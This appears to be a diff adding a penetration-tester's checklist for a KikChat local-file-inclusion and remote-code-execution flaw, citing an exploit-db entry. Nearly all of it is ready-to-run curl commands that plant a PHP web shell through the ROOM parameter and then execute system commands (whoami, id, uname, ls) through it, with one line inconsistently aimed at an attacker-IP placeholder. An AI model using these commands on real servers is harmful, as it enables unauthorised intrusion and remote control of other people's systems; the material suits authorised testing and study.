@@ -1,0 +1,6 @@
+- KikChat - Local File Inclusion (LFI) / Remote Code Execution (RCE)
+	- [ ] https://www.exploit-db.com/exploits/30235
+	- [ ] `curl -v http://<Target-IP>/8678576453/rooms/get.php?name=shell.php&ROOM=<?php system($cmd); ?>`
+	- [ ] `curl -v http://<Attker-IP>/8678576453/rooms/get.php?name=info.php&ROOM="<?php phpinfo()+?>"`
+	- [ ] `curl -s http://192.168.XX.218/8678576453/rooms/shell.php?cmd=whoami;id;uname -a;pwd;ls -al`
+	- [ ] robot.txt
